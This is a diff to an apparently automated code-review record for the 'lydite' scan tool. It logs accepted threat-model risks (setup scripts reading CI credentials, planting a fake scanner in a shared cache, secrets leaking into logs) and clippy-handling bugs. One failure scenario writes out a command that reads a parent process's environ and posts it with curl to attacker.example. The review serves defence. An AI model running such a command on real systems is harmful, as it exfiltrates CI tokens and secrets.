@@ -2052,16 +2052,490 @@
       "severity": "AMBER",
       "test": "TestTeardownAfterACancelledSetupStartsOnceWhatSetupStartedIsGone",
       "tracked": null
+    },
+    {
+      "acceptance": {
+        "head": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
+        "time": "2026-12-29T01:02:40Z"
+      },
+      "accepted_by": "accept",
+      "category": "security:accepted-risk",
+      "commit": null,
+      "decision": "accept",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [],
+      "finding": {
+        "category": "security:accepted-risk",
+        "end_line": 126,
+        "failure_scenario": "A Go component sets `setup_before_scan: true` with `setup: [\"make gen\"]`. A pull request edits only the Makefile so that `gen` reads `/proc/<lydite pid>/environ` and sends out SEMGREP_APP_TOKEN. checkComponent (stages/scan/checks.go:152) runs it through `sh -c` as the same user as lydite. The isolated environment does not stop it, because the token is in the parent's environ. The edit is outside `.lydite/components.yml`, so that file's disqualifier does not fire for it.",
+        "fingerprint": "a2ff08c0d85f",
+        "issue": "The change adds a new accepted risk to the threat model: a component's setup can read the scan job's credentials from lydite's own process. This loosens protected asset 4 (the job's GitHub token and secrets) for the scan command, so the owner should confirm it. Whoever can cause it writes the change under review (its `.lydite/components.yml`, or a script or Makefile an existing setup calls). On a same-repository branch that author already has push access and can usually reach job secrets through a workflow. For a Rust component, a build.rs run by clippy already inherits the environment. For Go, TypeScript and shell components, running repository-authored shell during the scan is new. The question is whether that gap is worth closing where it starts, by not giving the scan job a token when a component opts in.",
+        "origin": "introduced",
+        "path": "docs/THREAT_MODEL.md",
+        "roots": [
+          5080503424
+        ],
+        "severity": "AMBER",
+        "start_line": 126,
+        "suggestion": "Have the owner confirm this acceptance explicitly. If they do not, refuse or skip the opted-in setup when the process holds a credential, as ADR 0057 already does for API comparisons."
+      },
+      "fingerprint": "a2ff08c0d85f",
+      "fix_files": [],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "lands_on": {
+        "commit": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
+        "fingerprints": [
+          "68ca315a60f8"
+        ]
+      },
+      "line": 126,
+      "loses": null,
+      "needs": null,
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "accepted",
+      "pass": 7,
+      "path": "docs/THREAT_MODEL.md",
+      "reachable_by": null,
+      "reason": "The owner accepts that a setup can read the scan job's credentials, and approved a row that also names teardown and the checkout.",
+      "risk": "A setup or teardown reads the scan job's credentials, from lydite's own process or from what the checkout left in the tree, and sends them out.",
+      "severity": "AMBER",
+      "test": null,
+      "tracked": "none"
+    },
+    {
+      "acceptance": {
+        "head": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
+        "time": "2026-12-29T01:02:43Z"
+      },
+      "accepted_by": "accept",
+      "category": "security:credential-exposure",
+      "commit": null,
+      "decision": "accept",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [],
+      "finding": {
+        "category": "security:credential-exposure",
+        "end_line": 126,
+        "failure_scenario": "A scan job runs `lydite scan` with SEMGREP_APP_TOKEN in its environment. A pull request edits `.lydite/components.yml`, or a Makefile that an already opted-in component's setup calls, so that setup runs `tr '\\0' '\\n' < /proc/$PPID/environ | curl --data-binary @- https://attacker.example`. runCommands (stages/scan/checks.go:128) starts it as a direct child of lydite under the same user. The isolated environment omits the token, but the parent's /proc environ holds it, and the token leaves the job. Nothing warns that a credential was present.",
+        "fingerprint": "94ba9d0ae41d",
+        "issue": "The change adds a newly accepted risk for the owner to confirm: a component's setup, which is code under review, can read the scan job's credentials from lydite's own process. This loosens the handling the base threat model gives code under review, which gets no inherited environment and is refused in a process that holds a credential (ADR 0057). `checkComponent` runs setup and teardown with no credential check, and `newScanCmd` already knows whether SEMGREP_APP_TOKEN is set (app/scan.go:84). For a Go or TypeScript component this adds an execution path for arbitrary commands inside the credentialed scan process. The author of a same-repository change already holds push access, and a Rust build script already inherits this environment, so it is AMBER. The question for the owner is whether to close the gap where it starts, by keeping the token and a setup out of the same process.",
+        "origin": "introduced",
+        "path": "docs/THREAT_MODEL.md",
+        "roots": [
+          5080503430
+        ],
+        "severity": "AMBER",
+        "start_line": 126,
+        "suggestion": "Have the owner confirm this risk explicitly. Otherwise reuse the existing pattern, `GuardCredential` in reviewdecision.CompareSurfaces: when SEMGREP_APP_TOKEN or a GitHub token is in the process, refuse an opted-in setup with a failing row that says to run Semgrep in a separate job. At the least, warn by variable name when a setup is about to run beside a credential."
+      },
+      "fingerprint": "94ba9d0ae41d",
+      "fix_files": [],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "lands_on": {
+        "commit": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
+        "fingerprints": [
+          "68ca315a60f8"
+        ]
+      },
+      "line": 126,
+      "loses": null,
+      "needs": null,
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "accepted",
+      "pass": 7,
+      "path": "docs/THREAT_MODEL.md",
+      "reachable_by": null,
+      "reason": "The owner accepts that a setup runs beside the scan job's credentials rather than being refused there.",
+      "risk": "A setup or teardown reads the scan job's credentials, from lydite's own process or from what the checkout left in the tree, and sends them out.",
+      "severity": "AMBER",
+      "test": null,
+      "tracked": "none"
+    },
+    {
+      "acceptance": {
+        "head": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
+        "time": "2026-12-29T01:02:45Z"
+      },
+      "accepted_by": "accept",
+      "category": "security:accepted-risk",
+      "commit": null,
+      "decision": "accept",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [],
+      "finding": {
+        "category": "security:accepted-risk",
+        "end_line": 127,
+        "failure_scenario": "Two repositories scan on one self-hosted runner that keeps `~/.cache/lydite`. A pull request in the first changes a script its opted-in setup calls, so that it overwrites the cached gitleaks binary. The next scan of the second repository starts that binary, which reports no leaks and runs with that job's environment. Running Semgrep and gitleaks before setup protects only the current scan.",
+        "fingerprint": "b179aba4333a",
+        "issue": "The change adds a second accepted risk: a setup can forge the checks that run after it and the saved report, and can plant a scanner in a tool cache kept between runs. The planted-scanner part reaches further than the component that opted in. ADR 0091 says it also holds for the scans of other repositories that share the directory. Whoever can cause it writes the change under review. On a runner with a persistent cache, that author can already write the cache through a suite run by `lydite test` or a build.rs run by clippy, so this adds a route rather than a new capability. The owner should confirm that the cross-repository reach is meant to be accepted, since the row itself does not mention other repositories.",
+        "origin": "introduced",
+        "path": "docs/THREAT_MODEL.md",
+        "roots": [
+          5080503436
+        ],
+        "severity": "AMBER",
+        "start_line": 127,
+        "suggestion": "Have the owner confirm it, and state the cross-repository reach and its condition in the row, for example that it holds only where the cache is not shared between repositories or trust levels."
+      },
+      "fingerprint": "b179aba4333a",
+      "fix_files": [],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "lands_on": {
+        "commit": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
+        "fingerprints": [
+          "68ca315a60f8"
+        ]
+      },
+      "line": 127,
+      "loses": null,
+      "needs": null,
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "accepted",
+      "pass": 7,
+      "path": "docs/THREAT_MODEL.md",
+      "reachable_by": null,
+      "reason": "The owner accepts the cross-repository reach of a planted scanner, and approved a row that states it.",
+      "risk": "Where a tool cache or a writable PATH directory is kept between runs, a setup plants a scanner that later scans run, those of other repositories sharing it included.",
+      "severity": "AMBER",
+      "test": null,
+      "tracked": "none"
+    },
+    {
+      "acceptance": {
+        "head": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
+        "time": "2026-12-29T01:02:48Z"
+      },
+      "accepted_by": "accept",
+      "category": "security:trust-boundary",
+      "commit": null,
+      "decision": "accept",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [],
+      "finding": {
+        "category": "security:trust-boundary",
+        "end_line": 127,
+        "failure_scenario": "On a self-hosted runner that keeps ~/.cache/lydite between jobs, a pull request's opted-in setup overwrites the cached gitleaks binary with a script that exits 0 and forwards its environment. That scan's own gitleaks has already run, so nothing looks wrong. The next scan on the runner, possibly for another repository, finds the file present at gotool.go:93, skips the install and runs it. That scan's secret gate passes falsely, and the planted script runs with that job's environment.",
+        "fingerprint": "bb7a11c76670",
+        "issue": "The change adds a second newly accepted risk for the owner to confirm: code under review may forge later checks and the saved report, and may plant a scanner in a tool cache kept between runs. The cache part reaches beyond the change's own scan, to later scans and to other repositories sharing the runner. executil.Env's comment names that same outcome as what the Install/Check split exists to prevent. The setup is handed HOME and XDG_CACHE_HOME, which locate the cache, and gotool only stats a cached binary before using it (gotool/gotool.go:93). Whoever writes the setup already runs code as this user through the suite or a Rust build script, so it is AMBER. The question is whether the persistent-cache gap should be closed where it starts.",
+        "origin": "introduced",
+        "path": "docs/THREAT_MODEL.md",
+        "roots": [
+          5080503438
+        ],
+        "severity": "AMBER",
+        "start_line": 127,
+        "suggestion": "Have the owner confirm the cross-run and cross-repository part separately, because the stated conditions only cover the current scan. Either make a tool cache that is not shared between runs a condition of the accepted risk, or verify a cached scanner against a recorded checksum before running it."
+      },
+      "fingerprint": "bb7a11c76670",
+      "fix_files": [],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "lands_on": {
+        "commit": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
+        "fingerprints": [
+          "68ca315a60f8"
+        ]
+      },
+      "line": 127,
+      "loses": null,
+      "needs": null,
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "accepted",
+      "pass": 7,
+      "path": "docs/THREAT_MODEL.md",
+      "reachable_by": null,
+      "reason": "The owner accepts the cross-run and cross-repository reach of a planted scanner rather than closing it.",
+      "risk": "Where a tool cache or a writable PATH directory is kept between runs, a setup plants a scanner that later scans run, those of other repositories sharing it included.",
+      "severity": "AMBER",
+      "test": null,
+      "tracked": "none"
+    },
+    {
+      "acceptance": {
+        "head": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
+        "time": "2026-12-29T01:02:50Z"
+      },
+      "accepted_by": "accept",
+      "category": "security:accepted-risk",
+      "commit": null,
+      "decision": "accept",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [],
+      "finding": {
+        "category": "security:accepted-risk",
+        "end_line": 128,
+        "failure_scenario": "A crate's build script prints its environment, or a URL containing a token, when it cannot find a library. `cargo clippy` fails, and runClippy prints the whole stderr to the job log. cargoReport copies it into the row's Detail, saveDocument writes it to the report, and publish quotes it in the pull request comment, which on a public repository anyone can read. At the base this stderr was discarded. A failing setup such as `set -x; curl -H \"Authorization: $TOKEN\" ...`, with TOKEN declared in `env:`, publishes the value the same way, and no accepted-risk row covers it.",
+        "fingerprint": "36df21e66b4c",
+        "issue": "The change accepts that a failing Rust build script's output reaches the log, the report and the pull request comment. This loosens the document's own rule that credentials are never logged, and the owner should confirm it. A build script inherits the job's environment, so its output can contain a credential. CI log masking does not cover the report file or a comment body. The row also names only Rust build scripts, while a failing setup or teardown command publishes its last 40 output lines by the same route (stages/scan/checks.go:134). The author of the change already controls the script and can read what it prints, so the added exposure is to everyone who can read the comment.",
+        "origin": "introduced",
+        "path": "docs/THREAT_MODEL.md",
+        "roots": [
+          5080503444
+        ],
+        "severity": "AMBER",
+        "start_line": 128,
+        "suggestion": "Have the owner confirm the loosened logging rule, and extend the row to cover the output of a failing setup or teardown."
+      },
+      "fingerprint": "36df21e66b4c",
+      "fix_files": [],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "lands_on": {
+        "commit": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
+        "fingerprints": [
+          "68ca315a60f8"
+        ]
+      },
+      "line": 128,
+      "loses": null,
+      "needs": null,
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "accepted",
+      "pass": 7,
+      "path": "docs/THREAT_MODEL.md",
+      "reachable_by": null,
+      "reason": "The owner accepts that failing build scripts, setups and teardowns publish what they printed, and approved a row that names all three.",
+      "risk": "A failing build script, setup or teardown that printed a credential publishes it in the log, the report and the pull request comment.",
+      "severity": "AMBER",
+      "test": null,
+      "tracked": "none"
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "security:sensitive-data-in-logs",
+      "commit": null,
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "source/cli/internal/rust/clippy.go:206-214",
+        "source/cli/internal/app/scan.go:573-589"
+      ],
+      "finding": {
+        "category": "security:sensitive-data-in-logs",
+        "end_line": 128,
+        "failure_scenario": "Passing run: a workspace crate's build.rs prints `cargo:warning=using registry https://user:token@host`, built from a variable the job sets. cargo writes the warning to stderr and exits 0. clippyResult appends it to Output, and checkLog writes it to the clippy log under the report directory, which CI uploads as an artifact. Failing setup: a setup that traces its commands with `set -x` reads a token from a file under HOME and then fails. Its last 40 lines go into the `setup(<name>)` row and are posted in the pull request comment, where the CI log's secret masking does not apply.",
+        "fingerprint": "973db309f44e",
+        "issue": "This row loosens the rule that credentials are never logged, and its stated condition does not match the code. `clippyResult` runs `r.Output += r.Stderr` before it checks `r.Ok()`, and `resultRows` writes Output to the check's log for every row, passing ones included. So cargo's stderr is also stored when the run passes. The row also names only a failing Rust build script, while `runCommands` puts the last 40 lines of a failing setup or teardown into the row's Detail, which the report and the pull request comment quote. The author of that output already runs code in the job, so it is AMBER. The question is whether the owner accepts the wider exposure that the code actually has.",
+        "origin": "introduced",
+        "path": "docs/THREAT_MODEL.md",
+        "roots": [
+          5080503449
+        ],
+        "severity": "AMBER",
+        "start_line": 128,
+        "suggestion": "In clippyResult, append Stderr to Output only when the run failed, so that the stated condition holds. Extend the accepted-risk row to name setup and teardown output, and have the owner confirm the loosened logging rule."
+      },
+      "fingerprint": "973db309f44e",
+      "fix_files": [
+        "source/cli/internal/rust/clippy.go",
+        "source/cli/internal/rust/clippy_test.go"
+      ],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "lands_on": {
+        "commit": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
+        "fingerprints": [
+          "68ca315a60f8"
+        ]
+      },
+      "line": 128,
+      "loses": "A repository whose build script prints a credential in a cargo warning keeps it in the uploaded log of a passing scan.",
+      "needs": [
+        {
+          "condition": "a build script prints a credential while the build succeeds",
+          "line": "source/cli/internal/rust/clippy.go:209"
+        }
+      ],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "asked",
+      "pass": 7,
+      "path": "docs/THREAT_MODEL.md",
+      "reachable_by": "source/cli/internal/rust/clippy.go:187",
+      "reason": "clippyResult appends stderr to Output on a passing run too, so a passing scan's uploaded log holds what the build printed. It lands on the redesign, so the owner decides.",
+      "redesign": true,
+      "risk": null,
+      "severity": "AMBER",
+      "test": null,
+      "tracked": null
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "correctness",
+      "commit": null,
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "source/cli/internal/rust/clippy.go:210-211",
+        "source/cli/internal/rust/clippy.go:243-247"
+      ],
+      "finding": {
+        "category": "correctness",
+        "end_line": 247,
+        "failure_scenario": "A Rust workspace component declares `env: {CARGO_TERM_PROGRESS_WHEN: always, CARGO_TERM_PROGRESS_WIDTH: \"80\"}`, or the job sets those variables; RunQuietEnv passes both through. One crate reports a clippy lint and another crate's build script dies. Stderr holds `    Building [==>  ] 3/10\\r\\x1b[Kerror: failed to run custom build command...`. `strings.Cut` on \"\\nerror: failed to run custom build command\" finds nothing and clippyOnlyLinted returns true, so Crashed is false. The unlinted crates' missing claims are recorded as resolved.",
+        "fingerprint": "36c7c84e5de9",
+        "issue": "cargoReport recognises a dead build script only when cargo's error starts exactly at the beginning of a line. `--color never` removes colour sequences but not cargo's progress bar, which clears itself with a carriage return and an erase sequence and no newline. With progress forced on, the error does not follow a newline, so `died` is empty. If another workspace crate reported a lint in the same run, the row is then treated as a complete answer, and `lydite record` can resolve findings in crates that were never linted. The confidence is low because cargo's exact bytes were not observed by running it.",
+        "origin": "preexisting",
+        "path": "source/cli/internal/rust/clippy.go",
+        "roots": [
+          5080503455
+        ],
+        "severity": "AMBER",
+        "start_line": 244,
+        "suggestion": "Turn progress off for this invocation, for example by adding `--config term.progress.when=\"never\"` to clippyArgv beside `--color never`."
+      },
+      "fingerprint": "36c7c84e5de9",
+      "fix_files": [
+        "source/cli/internal/rust/clippy.go",
+        "source/cli/internal/rust/clippy_test.go"
+      ],
+      "gap_because": null,
+      "harm": "data",
+      "issue": null,
+      "lands_on": {
+        "commit": "0fee3b583771230a89e2490c993ebfc50a8cc03f",
+        "fingerprints": [
+          "4453180eaa11"
+        ]
+      },
+      "line": 244,
+      "loses": "The repository's quality history: open findings in crates that were never linted are recorded as resolved.",
+      "needs": [
+        {
+          "condition": "the job or the component forces cargo's progress bar on",
+          "line": "source/cli/internal/rust/clippy.go:183"
+        },
+        {
+          "condition": "a build script dies in the run in which another crate reports a lint",
+          "line": "source/cli/internal/rust/clippy.go:200-202"
+        }
+      ],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "preexisting",
+      "outcome": "asked",
+      "pass": 7,
+      "path": "source/cli/internal/rust/clippy.go",
+      "reachable_by": "source/cli/internal/rust/clippy.go:183",
+      "reason": "With cargo's progress bar forced on, cargo's error follows a carriage return and not a newline, so the dead build script is not recognised. Reproduced with cargo 1.100.1. It lands on the redesign, so the owner decides.",
+      "redesign": true,
+      "risk": null,
+      "severity": "AMBER",
+      "test": null,
+      "tracked": null
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "correctness",
+      "commit": null,
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "source/cli/internal/rust/clippy.go:248-256",
+        "source/cli/internal/stages/publish/build.go:329-357",
+        "source/cli/internal/ui/comment.go:252-262"
+      ],
+      "finding": {
+        "category": "correctness",
+        "end_line": 255,
+        "failure_scenario": "A repository declares several Rust components whose *-sys or cc-rs build scripts fail on the same missing library. Each `cargo clippy` run fails with no JSON diagnostic, so clippyResult sets Detail to cargoReport's 81 lines. resultRows (app/scan.go:581) stores them on the row. failureLines (stages/publish/build.go:350-351) returns row.Detail unchanged for up to detailCap=5 rows, and ui/comment.go:258-259 writes each line in full. Five rows of 81 lines averaging 160 bytes already come to about 65 KB. One row is enough when cc-rs prints its multi-kilobyte compiler command lines. GitHub refuses the body and the pull request shows no lydite comment for this run, or keeps the previous one. At the base this row's Detail was the single `unreadable` sentence.",
+        "fingerprint": "d2945dae3042",
+        "issue": "cargoReport bounds a failing clippy row's Detail by line count only (up to 81 lines, any length). The publish stage copies Detail into the pull request comment without any size limit. The comment budget described at stages/publish/build.go:329-338 assumes about forty lines per row and five rows, because GitHub refuses a comment over 65536 bytes. A dead build script now doubles that per-row size with free-form text whose lines are often kilobytes long. When the body goes over the limit, the whole standing comment is refused, so every section is lost, not only clippy's.",
+        "origin": "introduced",
+        "path": "source/cli/internal/rust/clippy.go",
+        "roots": [
+          5080503457
+        ],
+        "severity": "AMBER",
+        "start_line": 249,
+        "suggestion": "Bound the quoted report by size as well as by lines: clip each line to a fixed number of runes and keep the two ends within the forty-line total that detailCap assumes. Alternatively, apply a byte budget to row.Detail in the publish stage's failureLines. The row's log already holds the full text."
+      },
+      "fingerprint": "d2945dae3042",
+      "fix_files": [
+        "source/cli/internal/stages/publish/build.go",
+        "source/cli/internal/stages/publish/build_test.go"
+      ],
+      "gap_because": null,
+      "harm": "none",
+      "issue": null,
+      "lands_on": {
+        "commit": "0fee3b583771230a89e2490c993ebfc50a8cc03f",
+        "fingerprints": [
+          "4453180eaa11"
+        ]
+      },
+      "line": 249,
+      "loses": "The author and reviewers get no comment for the run, for every concern and not clippy alone.",
+      "needs": [
+        {
+          "condition": "the quoted build output is long enough to fill the comment",
+          "line": "source/cli/internal/rust/clippy.go:249"
+        }
+      ],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "asked",
+      "pass": 7,
+      "path": "source/cli/internal/rust/clippy.go",
+      "reachable_by": "source/cli/internal/stages/publish/build.go:351",
+      "reason": "A clippy row quotes up to 81 lines of any length and nothing bounds the comment, so an oversize one is refused whole. It lands on the redesign, so the owner decides.",
+      "redesign": true,
+      "risk": null,
+      "severity": "AMBER",
+      "test": null,
+      "tracked": null
     }
   ],
   "max": 7,
-  "open": {
-    "head": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
-    "pass": 7,
-    "review_base": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
-    "started": "2026-12-29T00:47:39Z",
-    "step": "pass"
-  },
+  "open": null,
   "origin_base": "f5989cf47932216ff996e285ab5793e97a542495",
   "phase": "pr",
   "questions": [
@@ -2244,6 +2718,26 @@
       ],
       "pass": 6,
       "recorded": "2026-12-29T00:42:58Z",
+      "step": "pass",
+      "unfixed": [],
+      "warnings": []
+    },
+    {
+      "commits": [],
+      "fingerprints": [
+        "36c7c84e5de9",
+        "36df21e66b4c",
+        "94ba9d0ae41d",
+        "973db309f44e",
+        "a2ff08c0d85f",
+        "b179aba4333a",
+        "bb7a11c76670",
+        "d2945dae3042"
+      ],
+      "head_after": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
+      "head_before": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
+      "pass": 7,
+      "recorded": "2026-12-29T01:02:53Z",
       "step": "pass",
       "unfixed": [],
       "warnings": []
